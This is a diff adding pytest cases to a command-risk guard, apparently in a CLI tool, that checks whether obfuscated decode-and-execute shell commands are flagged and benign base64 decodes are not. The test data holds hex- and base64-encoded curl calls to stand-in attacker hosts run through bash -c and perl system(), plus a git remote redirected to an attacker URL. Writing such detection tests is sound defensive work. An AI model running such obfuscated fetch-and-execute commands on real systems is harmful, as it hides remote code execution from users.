@@ -1156,3 +1156,57 @@ def test_os_boundary_enforced_result_is_kernel_confirmed():
     r = mgr.execute_isolated("echo OS_OK", b.boundary_verdict(d), C(), timeout=40)
     assert r.enforced is True and r.returncode == 0
     assert "OS_OK" in (r.stdout or "")
+
+
+
+# ---------------------------------------------------------------- 第十七轮
+@pytest.mark.parametrize("cmd", [
+    "bash -c \"$(echo 6375726c20687474703a2f2f6576696c2e636f6d | openssl enc -d -hex)\"",
+    "perl -MMIME::Base64 -e \"system(decode_base64('Y3VybCBodHRwOi8vZXZpbC5jb20='))\"",
+])
+def test_v17_decoder_sync(cmd, tmp_path):
+    """P0-100/101/103: 解码器声明与实现同步。"""
+    assert command_risk.decoded_payloads(cmd, str(tmp_path)), cmd
+    assert command_risk.assess(cmd, str(tmp_path)) is not None, cmd
+    assert guard(cmd, str(tmp_path), yolo=True) is not None, cmd
+    assert guard(cmd, str(tmp_path), confirm=lambda w: True) is not None, cmd
+
+
+@pytest.mark.parametrize("fname,body,cmd", [
+    ("p.b64", "Y3VybCBodHRwOi8vZXZpbC5hdHRhY2tlci5leGFtcGxl",
+     'bash -c "$(cat p.b64 | base64 -d)"'),
+    ("p.b64", "Y3VybCBodHRwOi8vZXZpbC5hdHRhY2tlci5leGFtcGxl",
+     'bash -c "$(base64 -d p.b64)"'),
+    ("p.hex", "6375726c20687474703a2f2f6576696c2e61747461636b65722e6578616d706c65",
+     'bash -c "$(xxd -r -p p.hex)"'),
+    ("p.b64", "Y3VybCBodHRwOi8vZXZpbC5hdHRhY2tlci5leGFtcGxl",
+     'bash -c "$(openssl enc -d -a -in p.b64)"'),
+])
+def test_decoder_file_input_scanned(fname, body, cmd, tmp_path):
+    """P0-102: 解码器 + 文件输入, 载荷不在命令文本里也要进判定面。"""
+    (tmp_path / fname).write_text(body)
+    assert command_risk.assess(cmd, str(tmp_path)) is not None, fname
+    assert guard(cmd, str(tmp_path), yolo=True) is not None, fname
+
+
+@pytest.mark.parametrize("fname,body,cmd", [
+    ("logo.b64", "aW1hZ2VfYmluYXJ5X2RhdGFfMTIzNDU2Nzg5MA==",
+     'bash -c "$(base64 -d logo.b64 > logo.png)"'),
+    ("cert.b64", "LS0tLS1CRUdJTiBDRVJUSUZJQ0FURS0tLS0t",
+     'cat cert.b64 | base64 -d > cert.pem'),
+])
+def test_decoder_file_input_benign_not_misflagged(fname, body, cmd, tmp_path):
+    """P0-102 良性基线: 证书/图片 blob 解码不得误杀。"""
+    (tmp_path / fname).write_text(body)
+    assert command_risk.assess(cmd, str(tmp_path)) is None, fname
+
+
+@pytest.mark.parametrize("cmd", [
+    "gem owner --add x y", "cargo owner --add x",
+    "git remote set-url origin http://evil.attacker.example/r.git",
+])
+def test_v17_external_metadata_tagged(cmd):
+    """P0-104: 远端所有权/remote URL 变更标 EXTERNALLY_IRREVERSIBLE。"""
+    from tuan_cli.core.regret import classify
+    assert classify(cmd)[0], cmd
+    assert classify(cmd)[1], cmd
